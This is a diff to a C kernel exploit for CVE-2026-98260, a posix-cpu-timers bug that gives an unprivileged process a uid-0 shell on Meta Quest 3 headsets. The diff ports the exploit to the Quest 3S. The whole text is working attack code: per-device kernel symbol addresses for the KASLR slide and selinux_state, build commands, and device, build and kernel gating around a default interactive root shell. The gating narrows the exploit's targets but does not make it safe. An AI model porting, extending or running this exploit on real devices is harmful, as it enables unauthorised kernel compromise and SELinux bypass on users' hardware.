@@ -2,7 +2,7 @@
  * SPDX-License-Identifier: MIT
  *
  * CVE-2026-98260 - posix cpu timers: unprivileged uid-0 shell
- * Port target : Meta Quest 3 (eureka), HorizonOS 2.10.0
+ * Port targets: Meta Quest 3 (eureka) and Quest 3S (panther), HorizonOS 2.10.0
  *               kernel 5.10.252-g6deb404545b9, Android 14, 6 CPUs
  *
  * The bug is the 5.10 begin_new_exec() ordering: after de_thread() the exec
@@ -53,7 +53,9 @@
  *
  * Build (API 34; API 21 fails TLS alignment for -static):
  *   aarch64-linux-android34-clang -static -O2 -Wall -pthread \
- *       -o timer timer_clean.c
+ *       -DTARGET_EUREKA  -o timer-eureka  timer_clean.c
+ *   aarch64-linux-android34-clang -static -O2 -Wall -pthread \
+ *       -DTARGET_PANTHER -o timer-panther timer_clean.c
  *
  * On any unverified state the process parks without reaping.  A failed
  * plant leaves a zombie behind; never reap it after the timer was armed.
@@ -82,6 +84,41 @@
 #include <sys/resource.h>
 #include <sys/stat.h>
 #include <sys/types.h>
+#include <sys/utsname.h>
+
+/*
+ * One source, two device builds.  The primitive and every struct layout are
+ * shared; only the three image addresses move between eureka (Quest 3) and
+ * panther (Quest 3S) on HorizonOS 2.10.  Addresses below were read from each
+ * device's own vmlinux with llvm-nm:
+ *
+ *   eureka  do_timer_create 0xffffffc0082bc7cc + 0x94 = 0xffffffc0082bc860
+ *   panther do_timer_create 0xffffffc0082bc69c + 0x94 = 0xffffffc0082bc730
+ *
+ * Build with -DTARGET_EUREKA or -DTARGET_PANTHER.  The default stays eureka
+ * so existing build lines keep producing the verified Quest 3 binary.
+ */
+#if !defined(TARGET_EUREKA) && !defined(TARGET_PANTHER)
+#define TARGET_EUREKA 1
+#endif
+#if defined(TARGET_EUREKA) && defined(TARGET_PANTHER)
+#error "build one target at a time: TARGET_EUREKA or TARGET_PANTHER"
+#endif
+
+#if defined(TARGET_PANTHER)
+#define TARGET_NAME  "panther"
+#define TARGET_LABEL "Quest 3S"
+/* One below the oldest calibrated 3S build (4183210015200610); newer passes. */
+#define TARGET_MIN_BUILD 4183210015200609ULL
+#else
+#define TARGET_NAME  "eureka"
+#define TARGET_LABEL "Quest 3"
+/* The gate the app uses too: equal or lower is too old. */
+#define TARGET_MIN_BUILD 53145330020900520ULL
+#endif
+/* Both calibrated 2.10 images share the addresses below. */
+#define TARGET_KERNEL     "5.10.252-g6deb404545b9"
+#define TARGET_KERNEL_ALT "5.10.252-g5f77d6a0d7d3"
 
 #define TR "/sys/kernel/tracing"
 #define CPU_TRIG 2
@@ -105,7 +142,7 @@
 #define CRED_UID_OFF 8ULL
 
 /*
- * Link-time (pre-KASLR) addresses for this exact image
+ * Link-time (pre-KASLR) addresses, selected per device below
  * (kernel 5.10.252-g6deb404545b9 from build 53145330026600520).
  *
  * LINK_TIMER_SITE is do_timer_create+0x94, the kzalloc() of struct k_itimer
@@ -113,8 +150,16 @@
  * and a 2 MB aligned KASLR slide preserves its low 21 bits.  Subtracting the
  * link-time address therefore recovers the slide for the current boot.
  */
+#if defined(TARGET_PANTHER)
+#define LINK_TIMER_SITE    0xffffffc0082bc730ULL
+#else
 #define LINK_TIMER_SITE    0xffffffc0082bc860ULL
+#endif
+#if defined(TARGET_PANTHER)
+#define LINK_SELINUX_STATE 0xffffffc00a9431d8ULL /* struct selinux_state, .bss */
+#else
 #define LINK_SELINUX_STATE 0xffffffc00a9531d8ULL /* struct selinux_state, .bss */
+#endif
 
 /*
  * Harmless, observable image-data symbol used only to prove that the derived
@@ -123,7 +168,11 @@
  * It lives in .data, is writable by its sysctl handler, and zeroing it (plus
  * the adjacent perf_event_mlock int) cannot damage the kernel.
  */
+#if defined(TARGET_PANTHER)
+#define LINK_PERF_PARANOID 0xffffffc00a6ea208ULL
+#else
 #define LINK_PERF_PARANOID 0xffffffc00a6fa208ULL
+#endif
 
 /* KASLR sanity window for arm64 VA_BITS=39: offset = 2^36 + (seed & mask). */
 #define KASLR_MIN 0x1000000000ULL
@@ -157,6 +206,14 @@ static int g_cpu = CPU_TRIG;
 static unsigned long long g_base;
 static unsigned long long g_timer_site;
 static unsigned long long g_slide;
+/* Set when ro.build.version.incremental is newer than the oldest calibrated
+ * build.  The old exact-match gate is gone: current and future 2.10 builds are
+ * allowed, while a too-old update is refused before tracefs. */
+static int g_build_verified;
+/* Kernel release read by target_gate().  Unverified kernels are allowed only
+ * after the app's explicit acknowledgement (RB_ACCEPT_UNVERIFIED_KERNEL=1). */
+static char g_kernel[128];
+static int g_kernel_verified;
 static unsigned g_timer_low21;
 static unsigned g_cred_low21;
 static int g_held;
@@ -1306,6 +1363,8 @@ static unsigned long long derive_slide(void)
 {
     unsigned long long s;
 
+    if (!g_build_verified)
+        return 0;
     if (!g_timer_site || g_timer_site < LINK_TIMER_SITE)
         return 0;
     s = g_timer_site - LINK_TIMER_SITE;
@@ -1815,6 +1874,66 @@ static void dump_child_caps(const char *tag, pid_t pid)
     }
 }
 
+/*
+ * Refuse to run a Quest 3 payload on a Quest 3S, and vice versa.  The two
+ * devices share a kernel family but not symbol addresses; running the wrong
+ * binary would only reach a failed calibration at best.  A build mismatch is
+ * refused before tracefs: the image addresses, slab geometry and timer
+ * allocation site are calibrated for one incremental build.
+ */
+extern int __system_property_get(const char *name, char *value);
+
+static int target_gate(void)
+{
+    char dev[128] = {0};
+    char build[128] = {0};
+    unsigned long long incremental = 0;
+    char *end = NULL;
+    struct utsname uts;
+    int n;
+
+    if (__system_property_get("ro.product.device", dev) <= 0 || !dev[0]) {
+        logf("[-] TARGET_MISMATCH: cannot read ro.product.device; "
+             "refusing to run\n");
+        return -1;
+    }
+    if (strcmp(dev, TARGET_NAME)) {
+        logf("[-] TARGET_MISMATCH: device=%s payload=%s (%s); refusing to run "
+             "the wrong device payload\n", dev, TARGET_NAME, TARGET_LABEL);
+        return -1;
+    }
+
+    n = __system_property_get("ro.build.version.incremental", build);
+    if (n > 0 && build[0])
+        incremental = strtoull(build, &end, 10);
+    if (n <= 0 || !build[0] || end == build || !end || *end ||
+        incremental <= TARGET_MIN_BUILD) {
+        logf("[-] BUILD_TOO_OLD: device=%s build=%s needs > %llu; "
+             "Rootbeer's exploit is unsupported for too old an update\n",
+             dev, build[0] ? build : "(unreadable)",
+             (unsigned long long)TARGET_MIN_BUILD);
+        return -2;
+    }
+
+    g_build_verified = 1;
+    if (uname(&uts) == 0)
+        snprintf(g_kernel, sizeof(g_kernel), "%s", uts.release);
+    else
+        g_kernel[0] = '\0';
+    g_kernel_verified = g_kernel[0] &&
+        (!strcmp(g_kernel, TARGET_KERNEL) ||
+         !strcmp(g_kernel, TARGET_KERNEL_ALT));
+
+    logf("[+] target=%s (%s) build=%s kernel=%s verified=1\n",
+         TARGET_NAME, TARGET_LABEL, build,
+         g_kernel[0] ? g_kernel : "(unreadable)");
+    if (!g_kernel_verified)
+        logf("[!] KERNEL_UNVERIFIED: kernel=%s is outside the calibrated set; "
+             "build gate passed, continuing after acknowledgement\n",
+             g_kernel[0] ? g_kernel : "(unreadable)");
+    return 0;
+}
+
 static int worker_main(int argc, char **argv)
 {
     unsigned char *raw;
@@ -1838,6 +1957,13 @@ static int worker_main(int argc, char **argv)
     if (argc > argi && !strcmp(argv[argi], "wait")) {
         int sm = 0;
         const char *cmd = NULL;
+        int gate;
+
+        /* The wait child is normally spawned by an already-gated parent, but
+         * a direct invocation must not skip the device/build check. */
+        gate = target_gate();
+        if (gate != 0)
+            return gate == -2 ? 5 : 4;
 
         if (argc > argi + 1) {
             if (!strcmp(argv[argi + 1], "shell") || !strcmp(argv[argi + 1], "sh"))
@@ -1896,6 +2022,25 @@ static int worker_main(int argc, char **argv)
     } else {
         /* Default: drop into an interactive root shell once uid 0 is reached. */
         shell_mode = 1;
+    }
+
+    {
+        int gate = target_gate();
+
+        if (gate != 0)
+            return gate == -2 ? 5 : 4;
+        /*
+         * Limit the blast radius of an unverified kernel: the app must show
+         * the warning and re-launch with this variable.  The read-only `ids`
+         * warm-up is exempt because it never plants or writes.
+         */
+        if (!ids_mode && !g_kernel_verified &&
+            !getenv("RB_ACCEPT_UNVERIFIED_KERNEL")) {
+            logf("[-] KERNEL_UNVERIFIED: kernel=%s requires explicit "
+                 "acknowledgement (RB_ACCEPT_UNVERIFIED_KERNEL=1)\n",
+                 g_kernel[0] ? g_kernel : "(unreadable)");
+            return 6;
+        }
     }
 
     /* Optional flag: use the rb_right branch so low capability bits survive. */
